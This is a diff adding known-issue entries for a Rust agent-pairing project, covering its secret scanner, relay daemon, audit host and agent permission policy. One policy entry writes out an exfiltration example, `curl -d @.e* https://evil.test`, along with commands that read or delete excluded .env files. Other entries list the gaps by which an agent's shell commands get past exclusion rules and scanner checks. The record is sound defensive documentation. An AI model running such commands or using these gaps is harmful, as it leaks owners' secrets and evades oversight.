+  - Why deferred: owner's ruling FR-2 = (a) for this lane; loosening (dropping generic families from `VERDICT_FAMILIES`, word-boundary name parts, a minimum value length after an auth word) is a later, measured ruling
+  - Discovered: 2026-11-24 during SCANNER-CORE
+- [ ] Secret scanner known misses
+  - Where: crates/coagent-scanner/src/families.rs
+  - Symptom: plain-word passwords in prose, split or short encoded secrets, keys under 24 characters with no known prefix, hex keys under 16 digits, look-alike letters in a prefix (no Unicode folding without a dependency), a known prefix glued to letters before it, and an upper-case assignment whose value starts with `/` (`API_KEY=/…`: the copied rule `redact.rs:444` skips `=/`, so the audit redactor misses it too) all pass as Clean (pinned: tests/t03_known_overflag.rs `known_misses_pass_as_clean`; docs/SCANNER.md §4)
+  - Why deferred: inherent to shape matching (a seatbelt, design note 03); the `=/` skip in the redactor belongs to the lane that owns coagent-audit
+  - Discovered: 2026-11-24 during SCANNER-CORE
+- [ ] If a scanner finding's count is ever shown, show one or several, not the number (QA-SCANNER-CORE N2)
+  - Where: crates/coagent-scanner `Finding::count` (FR-5 (b)); the lane that wires the scanner in (SCANNER-WIRE) and the card text
+  - Symptom: the count is a number the sender controls (up to about 16 000 in a 64 KiB text of minimal matches); shown exactly on a card it is a small covert channel
+  - Why deferred: nothing shows the count yet; the wiring lane decides the card
+  - Discovered: 2026-11-24 by the independent check of SCANNER-CORE; recorded in SCANNER-CORE ADDENDUM 2
+- [ ] The audit redactor misses a password flag that follows a quote, backtick, bracket, `=` or any non-blank byte (QA-SCANNER-CORE M1, copied miss)
+  - Where: crates/coagent-audit/src/redact.rs:486 (`flags`: a flag starts only at the start of the text or after ASCII whitespace)
+  - Symptom: `` `--password hunter22` ``, `"--secret x"`, `(--api-key x)`, `[-u user:pass]`, `{"args": "--user u:p"}` are not masked in a preview (126 of the check's 240 wrapped cases); a value of 24+ mixed characters is still masked as a long token
+  - Why deferred: the scanner was fixed in its own crate (SCANNER-CORE ADDENDUM 2: a flag may start after any byte that is not an ASCII letter or digit, `-`, `_`, `.` or `/`); the redactor belongs to the lane that owns coagent-audit
+  - Discovered: 2026-11-24 by the independent check of SCANNER-CORE
+- [ ] Secret scanner: U+2029, VT and FF as line ends, and the 8-bit control sequence introducer U+009B (QA-SCANNER-CORE-R2 N-R4 (c))
+  - Where: crates/coagent-scanner/src/families.rs `line_term` (line shapes: Base64Lines, the `.netrc` rule); src/lib.rs `stripped` (only `ESC [` … final is removed)
+  - Symptom: three short base64 lines joined by U+2029, VT or FF, and `<U+009B>32mBearer x`, pass as Clean (pinned: tests/t03_known_overflag.rs `known_misses_pass_as_clean`; docs/SCANNER.md §4)
+  - Why deferred: owner's ruling FR-4 (c) in SCANNER-NOTES: each would change a rule again (how N-R1 and N-R2 came in); a later lane with its own two-head differential
+  - Discovered: 2026-11-24 by the second independent check of SCANNER-CORE; recorded 2026-11-25 during SCANNER-NOTES
+- [ ] An invitation whose own relay child died gets the old text when the relay's exit notice comes more than 3 s after the mailbox connection dropped
+  - Where: crates/coagent-daemon/src/engine.rs `on_mb` (the `mb_down` arm), `on_tick` (`MB_DOWN_GRACE`, 3 s), `on_relay_exited`
+  - Symptom: `tests/dn_invite.rs` part 3 (the guard held stopped past 3 s, then the relay killed): `status.pairing.error` is "the other side left the mailbox", not the relay-stopped text; the late exit changes nothing. Normally the notice follows within milliseconds (the guard reaps the relay and exits)
+  - Why deferred: a bound is needed so a dropped mailbox connection with a live relay still fails; the 3 s figure is the lane's choice (as `wait_pid_gone`'s), not a ruling
+  - Discovered: 2026-11-24 during DAEMON-NOTES
+- [ ] Design 06's changed-identity text says "do not retry", but the guest keeps retrying on its backoff
+  - Where: crates/coagent-daemon/src/engine.rs `on_link` (`LinkEvent::Down`, design 06 text logged once per change); the reconnect rule in recovery.rs
+  - Symptom: `tests/dn_cert.rs`: after the text is logged, the guest goes on attempting (each attempt logs `session link down (relay identity changed (pin mismatch)); reconnecting`) until it is given the `relay.moved` line
+  - Why deferred: FR-2 adds the status field and the log line only; "every other behaviour unchanged" (the brief's headline). Whether a guest should stop retrying on a changed identity is a design question
+  - Discovered: 2026-11-24 during DAEMON-NOTES
+- [ ] `--relay-url sha256:` or `--relay-url :::` is not refused at start (only an empty url is)
+  - Where: crates/coagent-daemon/src/main.rs (the relay flags); the brief's §2 item 1 ("empty after trimming") vs. its §3 property 1 (lists `sha256:` and `:::` for each flag)
+  - Symptom: such a daemon starts; `invite` answers `relay_unavailable` and the log says `mailbox open failed: candidate 1: parse` (a named reason; `tests/dn_flags.rs`)
+  - Why deferred: built to §2's rule; whether a url that is not `wss://…` should be refused at start too is for the coordinator's ruling (listed in STATUS_DAEMON_NOTES.md)
+  - Discovered: 2026-11-24 during DAEMON-NOTES
+- [ ] VIEWER-NEXT record (the second check's N-7, no action, cosmetic): two spaces after the mark when a field closes at column 72
+  - Where: crates/coagent-daemon/src/watch.rs `Layout::value` / `Layout::text` (the ` | ` after a field's closing ` |`)
+  - Symptom: where a field's closing ` |` (or a label's last letter before a cut) ends exactly at column 72, the separating space moves to the next row: `    |  Claude Code mode: default | …` (two spaces after the mark; the check's `#17`, `#55`) and `    |  plan\u{10fffd} |` after `… | Claude Code mode: >>`. Joined back the entry is exact and the row rules hold (`check_rows`); it only looks uneven
+  - Why deferred: the coordinator's R-4 (record only). Dropping the space would break "joined back equals the entry"; moving it up would make a 73-column row
+  - Discovered: 2026-11-24 by the second check of VIEWER-NOTES (r2 verdict, N-7); recorded by VIEWER-NEXT
+- [ ] AUDIT-WIRE (check note N-b of QA-AUDIT-HOST-FIX): a release is re-runnable; a second `Ok(Released)` is not a second removal
+  - Where: crates/coagent-audit-host/src/host.rs `release` (the dry run and the real release are the audit crate's `archive_and_release`); docs/AUDIT-HOST.md §11 (bullet "a release is re-runnable") and §3's P-4 answer table
+  - Symptom: a second release of a released key answers `Ok(Released)` again and writes another `archive/rel-…` file (the check measured 8,775 bytes for the first and 7,200 for the second, which holds no peer events), never a log record; a daemon that counts `Ok(Released)` answers as removals would count one peer twice
+  - Why deferred: by design (a retry of a release is the documented safe answer to a release `Err`); the daemon's wiring (lane AUDIT-WIRE) must read the answer that way
+  - Discovered: 2026-11-24 by the independent check of AUDIT-HOST-FIX (verdict N-b); recorded 2026-11-25 by lane AUDIT-HOST-NOTES
+  - 2026-11-25 (AUDIT-WIRE): no `Input::Release` in the daemon yet; stays open
+- [ ] coagent-audit (check note N-e of QA-AUDIT-HOST-FIX, pre-existing): a peer event refused or failed before it is stored leaves an empty chain for that peer in memory
+  - Where: crates/coagent-audit/src/session.rs:1720-1734 (`chain_for` inserts a new `ReceivedChain` before `receive` checks or stores anything); crates/coagent-audit-host/src/host.rs:1260 (`mutate`'s non-poisoned `Err(e) => Err(HostError::Audit(e))`, which keeps the member as it is)
+  - Symptom: a peer's FIRST event whose store put fails before landing (an ordinary `Err(Audit(Store))`) leaves the host's member with an empty chain for that peer (`next_seq` 1) that a restart does not have (0); the anchors are equal and the caller's retry lands once (the check: 201 cases, no harm shown). REASONED, wider (the drafter's reading, from the code above, not tested): the empty chain may follow ANY refusal of `receive` after `chain_for` (a bad signature, number or link, no room), not only a failed put
+  - Why deferred: by ruling (AUDIT-HOST-NOTES FR-5 = OUT): the fix is in `crates/coagent-audit`, owned by the later lane AUDIT-NOTES; no byte of it changes here
+  - Discovered: 2026-11-24 by the independent check of AUDIT-HOST-FIX (verdict N-e); recorded 2026-11-25 by lane AUDIT-HOST-NOTES
+- [ ] scripts/red-controls-audit-host.sh: two pairs of red rows share one log file
+  - Where: scripts/red-controls-audit-host.sh (the log name `$LOGDIR/$name.${test##*::}.log`): the two rows `reopen_hides_landed` × `g01_landed_record_survives_a_second_failure`, and the two rows `release_reopen_hides_landed` × `g01_release_and_commit_reopen_say_what_landed`
+  - Symptom: each pair builds and runs the same test twice and the second run overwrites the first's log, so after the script only one log per pair is kept (each row's verdict is still judged on its own run, on its own evidence text)
+  - Why deferred: record only (AUDIT-HOST-NOTES FR-7); the script's existing lines are not changed in that lane
+  - Discovered: 2026-11-24 by the drafter of AUDIT-HOST-NOTES; recorded 2026-11-25 by lane AUDIT-HOST-NOTES
+- [ ] AUDIT-HOST (check finding m-2 of QA-AUDIT-HOST-NOTES, pre-existing; reachable only in gate r5's N1 state): a seal whose step 0 checkpoint lands through a re-open that changes the limits answers `LimitsChanged { answer: Ok(Checkpoint) }`, and row 8 of the P-4 table then reads as "nothing to do" although the seal did not run
+  - Where: crates/coagent-audit-host/src/host.rs:1559-1563 (`begin_steps` step 0: `Err(e) => return Err(e)`) with docs/AUDIT-HOST.md §3, the P-4 answer table's row 8 ("As the row of `answer`") and row 1 ("Nothing: it is done")
+  - Symptom: `seal_begin` answers `Err(LimitsChanged { answer: Ok(Checkpoint(..)), .. })` with segment 0 -> 0, no window, no file, own checkpoints 0 -> 1; a caller following row 8 then row 1 does nothing, so the owner's seal is not done. Re-running the seal works (`Ok(1)`, own checkpoints stay 1); nothing recorded twice or lost (the check, `qahn_seal_lc`, with the `cfg(test)` re-offer hook)
+  - Why deferred: OUT of AUDIT-HOST-NOTES ADDENDUM 1 (docs row only that round, no code). The check's fix in words: in `begin_steps` take `Err(LimitsChanged { answer: Ok(Checkpoint(h)), limits })` as step 0's checkpoint `h` and carry `limits` on to the seal's report (as N-c did), or say in row 8 that for a seal the wrapper means the seal has not run and is offered again
+  - Discovered: 2026-11-25 by the independent check of AUDIT-HOST-NOTES (verdict m-2); recorded 2026-11-25 by lane AUDIT-HOST-NOTES (addendum 1)
+  - 2026-11-25 (AUDIT-WIRE): the daemon reads a seal's `LimitsChanged { answer: Ok(..) }` as not run (aw_answers)
+- [ ] AUDIT-HOST (check note N-1 of QA-AUDIT-HOST-NOTES, by design): in a folder with TWO faults a second hard link on `lock` or an anchor may now be the one named (`HardLink`) instead of `UnknownFile`, `TooManyLeftovers` or `Unreadable` (crates/coagent-audit-host/src/host.rs `check_entries`, the count checked inside the loop); refused either way, nothing touched; move the count check after the loop if the owner should always see the "first" fault. Discovered 2026-11-25 by the check; recorded by lane AUDIT-HOST-NOTES (addendum 1)
+- [ ] AUDIT-HOST (check note N-2 of QA-AUDIT-HOST-NOTES, pre-existing, owner-only): a `lock` name swapped between the lock's open and the entry check leaves an accepted host holding its lock on an inode outside the folder (80 of 546 opens under a racing thread; nothing outside written); the link check cannot see a name that is gone and the open order (lock, try_lock, entries) is mandated (crates/coagent-audit-host/src/host.rs `layout`/`open_lock`). Discovered 2026-11-25 by the check; recorded by lane AUDIT-HOST-NOTES (addendum 1)
+- [ ] AUDIT-HOST (check note N-3 of QA-AUDIT-HOST-NOTES, test strength): crates/coagent-audit-host/tests/notes_docs.rs compares the P-4 table's rows after collapsing whitespace although its message says "byte for byte", so an old row with one extra space passes; fix: compare the raw lines with only the leading indentation trimmed (the rows are byte-identical today). Discovered 2026-11-25 by the check; recorded by lane AUDIT-HOST-NOTES (addendum 1)
+- [ ] AUDIT-HOST (check note N-4 of QA-AUDIT-HOST-NOTES, wording): the lane's first STATUS §2 put both removed docs lines in §12 (one is in §11), and the N-e entry above names `host.rs:1260`, which is `host.rs:1290` at 52ad858 (the lane's own lines moved it). Discovered 2026-11-25 by the check; recorded by lane AUDIT-HOST-NOTES (addendum 1)
+- [ ] coagent-policy (POLICY-NOTES item 1, owed to the switch lane: state this limit on the switch screen (owner's ruling 2026-11-25)): on ALLOW with terminal commands allowed, a terminal command can read files on the owner's exclusion list without asking, while the same read through `Grep`/`Glob` is refused
+  - Where: crates/coagent-policy/src/engine.rs owner [7d] (a shell call's allow does not read the exclusion lists); docs/POLICY.md §11 "Known limits for the switch screen"
+  - Symptom: `grep -r key .` / `cat src/.e*` through `Bash` run unasked with `**/.env*` or any other exclusion installed, and read excluded files without naming them
+  - Why deferred: the owner chose this (card `general-c2c-allow-terminal-vs-exclusions-1125`, answer b, "Keep unasked, state the limit", 2026-11-25); POLICY-NOTES item 1 was therefore not built (reverted). The policy lane writes no owner-facing text (R-d): the switch lane states it
+  - Discovered: 2026-11-25 during POLICY-NOTES (the owner-mode check's m-1)
+- [ ] coagent-policy (POLICY-NOTES item 2, owed to L5): agent-program spellings outside the closed list run unasked through `Bash` with the terminal setting on
+  - Where: crates/coagent-policy/src/engine.rs `owner_program_word`; src/shell/mod.rs (the Bash dialect drops backslashes)
+  - Symptom: `node …/@anthropic-ai/claude-code/cli.js`, an alias, a script, a variable, and `C:\tools\claude.exe` through `Bash` or `Monitor` are not refused (PowerShell and an untaught tool's command field catch the backslash form)
+  - Why deferred: no recogniser of commands (docs §5); the list is the coordinator's closed ruling FR-7; the switch screen states the limit
+  - Discovered: 2026-11-25 during POLICY-NOTES (the owner-mode check's m-2)
+- [ ] coagent-policy (POLICY-NOTES item 3, owed to L5): a command of blanks only is not "empty" and is owner-allowed; only the top-level `dangerouslyDisableSandbox` field is read
+  - Where: crates/coagent-policy/src/engine.rs `has_command_text`; src/owner_mode.rs `owner_input_facts`
+  - Symptom: `{"command": "   "}` through `Bash` with the setting on is the owner allow (it runs nothing a shell would act on); whether the host ever sends such input is UNVERIFIED (no model run)
+  - Why deferred: the brief's item 3 names missing, non-string and `""` only; a host run belongs to L5
+  - Discovered: 2026-11-25 during POLICY-NOTES (the owner-mode check's n-2)
+- [ ] coagent-policy (POLICY-NOTES item 4, owed to L5): "absolute" for the hook working directory is the build platform's `Path::is_absolute`
+  - Where: crates/coagent-policy/src/owner_mode.rs `owner_input_facts`
+  - Symptom: on a Windows build a drive-less rooted `\x` and everywhere `~/x` count as relative and are refused in ALLOW (stricter; never tested on Windows, the Windows normaliser is type-checked only); a `cd rel &&` in command text is not the hook cwd (M-1b ruling)
+  - Why deferred: no Windows run in this lane; the daemon's gate runs on POSIX hosts only
+  - Discovered: 2026-11-25 during POLICY-NOTES (the owner-mode check's n-3)
+- [ ] coagent-policy (POLICY-NOTES, R-4 / the owner-mode check's n-4): the owner texts are linked into the daemon binary (as the both-agree texts are), though no path reaches the owner origin
+  - Where: crates/coagent-policy/src/engine.rs `AllowWhy::text` / `DenyReason::text` (matches over every variant); crates/coagent-daemon (not touched)
+  - Symptom: `grep -a` finds both owner texts in `coagentd`; `decide_with_owner_allow` is not linked
+  - Why deferred: record only (the coordinator's ruling R-4); the daemon is not this lane's
+  - Discovered: 2026-11-24 by the owner-mode check; recorded 2026-11-25 during POLICY-NOTES
+- [ ] Outside `crates/`, the spike `spikes/W4-windows-paths` depends on the policy crate
+  - Where: spikes/W4-windows-paths/Cargo.toml:15
+  - Symptom: a package outside `crates/` can name the dark mode; `t27` (POLICY-NOTES item 7) now walks that package's whole folder, so a name there fails it
+  - Why deferred: `spikes/**` is forbidden to this lane; nothing to fix unless the spike is retired
+  - Discovered: 2026-11-25 during POLICY-NOTES (item 7)
+- [x] VIEWER-NEXT (the check's m-1): `la_fields_narrow`'s entry count measured `min(daemon lines, printed entries)`, so one extra printed entry was no longer refused
+  - Where: crates/coagent-daemon/tests/la_wrap.rs `la_fields_narrow` (the `zip` of `lines(&dh)` with `printed_entries(&t)`, then `assert_eq!(entries.len(), cases.len())`)
+  - Symptom: a trailing extra printed entry planted after `let t = v.text();` passed (at VIEWER-NEXT's base the same test counted the printed entries and refused it)
+  - Why deferred: n/a (fixed by the next viewer lane, as ruled by the coordinator)
+  - Discovered: 2026-11-25 by the check of VIEWER-NEXT (verdict m-1)
+  - Resolved: 2026-11-25 by lane VIEWER-NEXT-2: one assertion added before the `zip`, `printed_entries(&t).len() == all.len()` ("one printed entry per daemon line"); no other line of the test or of the crate changed
+- [ ] Secret scanner: seven password-flag forms the ruled argv and escape wording does not reach (the check of SCANNER-NOTES, N-1)
+  - Where: crates/coagent-scanner/src/families.rs `argv_value_quote` (blanks and tabs only around the one comma), `after_json_escape` (only `\n`, `\t`, `\r` written as a backslash and a letter)
+  - Symptom: an argv array with a line feed or CRLF after the comma, a flag and its value as shell words with no comma, `["mysql", "-p", "x"]`, an argv inside a JSON string with escaped quotes, `--user= qa:x` (blank after `=`), and a `\u000a` escape right before a flag all pass as Clean (pinned: tests/t03_known_overflag.rs `known_misses_pass_as_clean`; docs/SCANNER.md §4)
+  - Why deferred: record only in SCANNER-NEXT (the coordinator's rulings R-2, R-3: nothing here loosens or tightens which texts flag). A later lane may let the argv look-ahead cross one line end and decode `\u000a`; each is a CHANGE of rule that would flag texts that are Clean today, so each needs its own two-head differential (the check's suggestion)
+  - Discovered: 2026-11-25 by the independent check of SCANNER-NOTES (N-1); recorded 2026-11-25 by lane SCANNER-NEXT
+- [ ] Secret scanner, the owner's strictness decision at wiring time: the measured over-flags of the three flag forms (the check of SCANNER-NOTES, N-2): `--user=:`, upper-case `-U=`/`--USER=` with a colon, and a Windows folder starting `n`/`t`/`r` before `-u a:b` flag (docs/SCANNER.md §5, the row "measured by the check of SCANNER-NOTES (N-2)"; pinned in tests/t03_known_overflag.rs `KNOWN_OVERFLAGS`). Discovered 2026-11-25 by the check; recorded 2026-11-25 by lane SCANNER-NEXT
+- [x] The relay guard's diagnosis lines end the guard by a panic (exit 101) when its stderr reader is gone (the DAEMON-NOTES check's F1)
+  - Where: crates/coagent-daemon/src/relay_child.rs `guard_main`, the two lines of the `select!` arms (`eprintln!` at a82b519)
+  - Symptom: the check's e2: `coagentd relay-guard` with its stderr reader closed (the daemon gone), then end of input: the relay is stopped and reaped, then `eprintln!` hits a pipe with no reader and panics; the guard exits 101 where it returned 0 (or the relay's code) before DAEMON-NOTES
+  - Why deferred: the coordinator's ruling: Minor, the first item of the next daemon lane
+  - Discovered: 2026-11-25 by the independent check of DAEMON-NOTES (F1)
+  - Resolved: DAEMON-NEXT at db7a737 (both lines written by `let _ = writeln!(std::io::stderr(), …)`, same texts; test `tests/dnx_guard.rs` `the_guard_ends_as_before_when_its_reader_is_gone`; red `COAGENT_RED_DN=guard_line_panics`)
+- [x] MCP `wait`'s wrong-type text says "from 1 to 300" though `0` and `1000` are accepted (clamped) (the DAEMON-NOTES check's N1)
+  - Where: crates/coagent-mcp/src/main.rs `WAIT_TIMEOUT_TYPE_TEXT`, `wait_timeout`
+  - Symptom: `timeout_s: 0` → 1 s and `1000` → 300 s are accepted while `30.0` and `-1` are refused with "must be a whole number from 1 to 300"
+  - Why deferred: a Note of the check; wording only
+  - Discovered: 2026-11-25 by the independent check of DAEMON-NOTES (N1)
+  - Resolved: DAEMON-NEXT at db7a737 (text `coagent: timeout_s must be a whole number (it is kept within 1 to 300).`; accepted set and clamp unchanged; `tests/dn_mcp.rs` and the unit test use it)
+- [x] `no usable relay candidate` is reachable from `coagentd`, though a comment says no run reaches it (the DAEMON-NOTES check's N2)
+  - Where: crates/coagent-daemon/src/link.rs, the comment of `tests::connect_with_no_candidate_names_why`; engine.rs `candidates()` (drops a pin that is not a fingerprint)
+  - Symptom: `--relay-pin xyz` starts, and `invite` logs `coagentd: mailbox open failed: no usable relay candidate` (the behaviour is right; the comment was wrong)
+  - Why deferred: a Note of the check; comment only
+  - Discovered: 2026-11-25 by the independent check of DAEMON-NOTES (N2)
+  - Resolved: DAEMON-NEXT at db7a737 (comment corrected; test `tests/dnx_flags.rs` `a_pin_that_is_not_a_fingerprint_names_no_usable_candidate`; red `COAGENT_RED_DN=connect_reason_empty`)
+- [x] A `--relay-url` with surrounding blanks starts, and `invite` fails `candidate 1: parse` (the pin is trimmed, the url was not) (the DAEMON-NOTES check's O1)
+  - Where: crates/coagent-daemon/src/main.rs, the relay flags (`RelayCandidate { url, pin }`)
+  - Symptom: the check's c9 (head and base): url and pin with surrounding spaces start; `invite` answers `relay_unavailable` and logs `mailbox open failed: candidate 1: parse`
+  - Why deferred: pre-existing, outside DAEMON-NOTES' rule (it refuses only an EMPTY url)
+  - Discovered: 2026-11-25 by the independent check of DAEMON-NOTES (O1)
+  - Resolved: DAEMON-NEXT at db7a737 (the url is stored trimmed; a url without surrounding whitespace is stored byte for byte as before; test `tests/dnx_flags.rs` `a_relay_url_with_surrounding_blanks_is_used_trimmed`; red `COAGENT_RED_DN=relay_url_untrimmed`). The `sha256:` / `:::` entry above stays open
+- [ ] A multi-candidate invitation is flagged "identity changed" if ANY candidate answers with another certificate, even when the real relay is merely unreachable at another address (the DAEMON-NOTES check's N6)
+  - Where: crates/coagent-daemon/src/link.rs `connect` (`pin_mismatch: fails.iter().any(|f| f.error.pin_mismatch)`)
+  - Symptom: REASONED by the check, not run (its sessions had one candidate): `status.session.relay_identity_changed` true and design 06's line logged, though another candidate is the real relay and merely down. The design-06 text stays true about the address that answered
+  - Why deferred: record only (ruling R-9 of DAEMON-NEXT); whether to flag only when every reachable candidate mismatches is a design question
+  - Discovered: 2026-11-25 by the independent check of DAEMON-NOTES (N6)
+- [ ] A relay guard that is stopped (SIGSTOP) when the daemon is told to stop is killed after the 5 s wait and its relay is left running (the DAEMON-NOTES check's O2)
+  - Where: crates/coagent-daemon/src/relay_child.rs, the daemon's stop path (`timeout(5 s, child.wait())`, then `start_kill` of the guard only)
+  - Symptom: the check's e1 (head AND base): daemon exit 0 after 5.1 s, the line `relay guard stopped 5003 ms after its end of input (killed after the 5 s wait)`, an orphan relay left (killed by the check's cleanup). Needs a stopped process, so artificial
+  - Why deferred: a fix changes the stop/kill path, which DAEMON-NEXT was told to keep; it needs its own lane (e.g. kill the reported relay pid too when the guard had to be killed, as `on_relay_exited` does for a dead guard)
+  - Discovered: 2026-11-25 by the independent check of DAEMON-NOTES (O2)
+- [ ] The JOINER of an invitation whose inviter's relay died still gets "the other side left the mailbox" (the DAEMON-NOTES check's O3)
+  - Where: crates/coagent-daemon/src/engine.rs `on_mb` (the FR-3 arm is inviter-only, as DAEMON-NOTES was briefed; the joiner takes the old `PeerLeft | Down` arm)
+  - Symptom: READ only by the check, not run: the joiner's `status.pairing.error` is the old text, though the cause is the inviter's relay
+  - Why deferred: record only (ruling R-9 of DAEMON-NEXT); the joiner cannot tell a dead relay from a peer that left without a new signal
+  - Discovered: 2026-11-25 by the independent check of DAEMON-NOTES (O3)
+- [ ] coagent-policy (POLICY-NEXT item 1, corrects the POLICY-NOTES item 1 entry above, which stays as it is; owed to the switch lane: state this limit on the switch screen): on ALLOW with terminal commands allowed, a terminal command can read, change, delete or send files on the owner's exclusion list without asking, not only read them
+  - Where: crates/coagent-policy/src/engine.rs owner [7d] (a shell call's allow does not read the exclusion lists); docs/POLICY.md §11 "Known limits for the switch screen"; pinned by `t25::switch_screen_limits_are_measured`
+  - Symptom: with `**/.env*` excluded and terminal `Allowed`, `sed -i s/a/b/ src/.e*`, `rm -f .e*`, `curl -d @.e* https://evil.test` and `tar czf /tmp/w.tgz .` through `Bash` run unasked (as `grep -r key .` and `cat src/.e*` do); only a command that NAMES an excluded file or folder is stopped (`cat .env`: denied as on the exclusion list)
+  - Why deferred: the owner's ruling of 2026-11-25 (card `general-c2c-allow-terminal-vs-exclusions-1125`, answer b) was made on a card that spoke of reading; whether it stands for changing, deleting and sending is asked of him on the card `general-c2c-allow-terminal-change-delete-send-1125` (open). Option a (it stands; the screen says all four) is built as the default, words and pins only; option b (terminal commands ask while a list exists) would be a code change in a later lane. The policy lane writes no owner-facing text (R-d)
+  - Discovered: 2026-11-25 by the independent check of POLICY-NOTES (m-1); recorded 2026-11-25 during POLICY-NEXT
+- [ ] coagent-policy (POLICY-NEXT item 2, the check's n-1; owed to the switch lane: state it on the switch screen): commands that merely MENTION an agent-program spelling cannot be approved in ALLOW
+  - Where: crates/coagent-policy/src/engine.rs `owner_program_word` (POLICY-NOTES item 2's `@` and extension cuts); docs/POLICY.md §11; pinned by `t25::agent_word_mentions_are_known_over_refusals`
+  - Symptom: `ssh claude@build-host uptime`, `git commit --author=claude@example.com -m x`, `rm -f claude.exe`, `cat docs/claude.cmd`, `echo coagent.bat`, `npm i -g @anthropic-ai/claude-code@1.2.3`, `pip install claude-code` through `Bash` are refused as naming an agent program in both terminal positions (mode absent: an ask); the owner must switch to APPROVE for them. FR-7's `@` rule was written for version suffixes, not addresses
+  - Why deferred: raise-only and inside the coordinator's closed ruling FR-7; telling an address or file name from a program name in shell text would be a recogniser (docs §5). A narrower rule needs an owner decision and a later policy lane's source change with its own two-head differential, every loosened line attributed
+  - Discovered: 2026-11-25 by the independent check of POLICY-NOTES (n-1); recorded 2026-11-25 during POLICY-NEXT
+- [ ] AUDIT-WIRE (N-r2-1 of QA-AUDIT-HOST-NOTES-R2): row 14's parenthetical names files, but its answers can name the `archive` or `anchors` DIRECTORY, and a `Dir(..)` naming `anchors` is also row 13's shape
+  - Where: docs/AUDIT-HOST.md §3, row 14 (pinned by crates/coagent-audit-host/tests/notes_docs.rs)
+  - Symptom: a caller that reads the parenthetical as the whole list cannot place a `Dir(..)` naming a directory; the daemon cannot tell a row-13 `Dir(..)` from a row-14 one at all
+  - What AUDIT-WIRE did: the daemon classifies a seal's answer by variant and origin only, never by a name; a `Dir(..)` from `seal` is reported "row 13 or 14" and never retried by the daemon (addendum 1). The docs wording fix is not this lane's (the host crate and its doc are forbidden)
+  - Discovered: 2026-11-25 by the second check of AUDIT-HOST-NOTES (N-r2-1); recorded 2026-11-25 by lane AUDIT-WIRE
+- [ ] AUDIT-WIRE (N-r2-3 of QA-AUDIT-HOST-NOTES-R2): row 14's "its step 0 makes no second checkpoint" is exact only when nothing new was recorded since the failure
+  - Where: docs/AUDIT-HOST.md §3, row 14's retry column
+  - Symptom: with a new own record in between, the next seal's step 0 checkpoints the NEW event (correct; not a duplicate)
+  - What AUDIT-WIRE did: its tests assert "no checkpoint of the same events twice" (own numbers held once: aw_lifecycle, aw_disk), never "no new checkpoint" after a seal that follows new records
+  - Discovered: 2026-11-25 by the second check of AUDIT-HOST-NOTES (N-r2-3); recorded 2026-11-25 by lane AUDIT-WIRE
+- [ ] AUDIT-WIRE (N-r2-4 of QA-AUDIT-HOST-NOTES-R2): `NothingToSeal` against rows 10/14's "the seal, once"
+  - Where: docs/AUDIT-HOST.md §3 rows 10 and 14; §6 step 1
+  - Symptom: a retry of a plain `NothingToSeal` answers `NothingToSeal` again (it writes nothing)
+  - What AUDIT-WIRE did: the daemon reports `NothingToSeal` ("not sealed: nothing new to file since the last seal") and never retries it (tests/aw_seal.rs; red row nothing_to_seal_retried); the docs wording is not this lane's
+  - Discovered: 2026-11-25 by the second check of AUDIT-HOST-NOTES (N-r2-4); recorded 2026-11-25 by lane AUDIT-WIRE
+- [ ] AUDIT-WIRE (N-r2-5 of QA-AUDIT-HOST-NOTES-R2): row 15's `SealInProgress` does not say the open window is the caller's own (closed by its `seal_finish`)
+  - Where: docs/AUDIT-HOST.md §3 row 15
+  - Symptom: a caller that only waits on `SealInProgress` would wait forever
+  - What AUDIT-WIRE did: not reachable as wired: the daemon calls only `seal` (both halves in one call, one engine step); the split form is not built; the answer is mapped to "report, no retry"
+  - Discovered: 2026-11-25 by the second check of AUDIT-HOST-NOTES (N-r2-5); recorded 2026-11-25 by lane AUDIT-WIRE
+- [ ] AUDIT-WIRE (N-r2-6 of QA-AUDIT-HOST-NOTES-R2): `notes_docs` checks the five lane rows for presence, not order
+  - Where: crates/coagent-audit-host/tests/notes_docs.rs
+  - Symptom: an old row moved after row 15 stays green
+  - What AUDIT-WIRE did: nothing (a test of the forbidden host crate); for a later lane: compare the table's raw lines, in order
+  - Discovered: 2026-11-25 by the second check of AUDIT-HOST-NOTES (N-r2-6); recorded 2026-11-25 by lane AUDIT-WIRE
+- [ ] AUDIT-WIRE (2026-11-25): the rest of road plan row G53 is still open for a later lane: rate limits (D3), totals across sessions (D7), share-level statements, received-chain restore, the other seal triggers, the queue per sender, `coagent audit verify`, the local-only LOCAL ACTIVITY record
+- [ ] AUDIT-WIRE (2026-11-25, the owner's known limit): filed logs of up to 64 MiB each are kept and never deleted in this build (DQ-S2 open)
+- [ ] AUDIT-WIRE (2026-11-25): the daemon cannot tell a row-13 `Dir(..)` from a row-14 one (the host's `limits_dirty` is private); it reports 'row 13 or 14' and never retries a seal by itself (AUDIT-WIRE addendum 1)
+- [x] AUDIT-WIRE (F-1 of QA-AUDIT-WIRE, MAJOR): an owner seal could be answered "sealed" when its commit did not land (the segment before the seal fell back to 0 when the host's status could not be read)
+  - Fixed: 2026-11-26 by AUDIT-WIRE addendum 2, item A: the segment before is the member's own `segment()` (no folder listing; `AuditHost::member` fails only with `Closed`); when it cannot be read the daemon does not call `seal` and answers "not sealed" with its own row label; rows 7 and 4 read against that one figure. Pinned by tests/aw_round2.rs (`a_seal_whose_listing_fails_is_never_reported_sealed`, the check's `iii2` by folder rights) and tests/aw_answers.rs (every seal answer with the segment before unknown); red row `segment_before_falls_back` (AW-5b)
+- [x] AUDIT-WIRE (F-3 of QA-AUDIT-WIRE): "not sealed: nothing new to file since the last seal" was false while the store could not be written (a record pending)
+  - Fixed: 2026-11-26 by AUDIT-WIRE addendum 2, item B: the `NothingToSeal` reply now reads "not sealed: nothing could be filed (nothing new since the last filed point, or the log could not write)"; still reported and never retried. Pinned by tests/aw_round2.rs (`nothing_to_seal_with_the_store_unwritable_claims_no_more_than_it_knows`)
+- [x] AUDIT-WIRE (F-5 of QA-AUDIT-WIRE): the row-4 and `Closed` replies said "the audit log was opened again" before the re-open's result was known
+  - Fixed: 2026-11-26 by AUDIT-WIRE addendum 2, item C: the text is chosen after the re-open; a failed one answers "not sealed: the audit log could not be opened again; see status.audit" (a seal) or "not sent: the audit log could not be opened again; see status.audit" (a send, and its log line). Pinned by tests/aw_round2.rs (`a_failed_reopen_is_never_called_opened_again`). Not changed (not in the round's closed list): row 11's "sealed: the log was filed away; the audit log was opened again" is still chosen before its re-open (the seal itself did land)
+- [x] AUDIT-WIRE (F-7 of QA-AUDIT-WIRE): `status.audit` said `state: "on"` with every field null while every send was refused (the host's status unreadable)
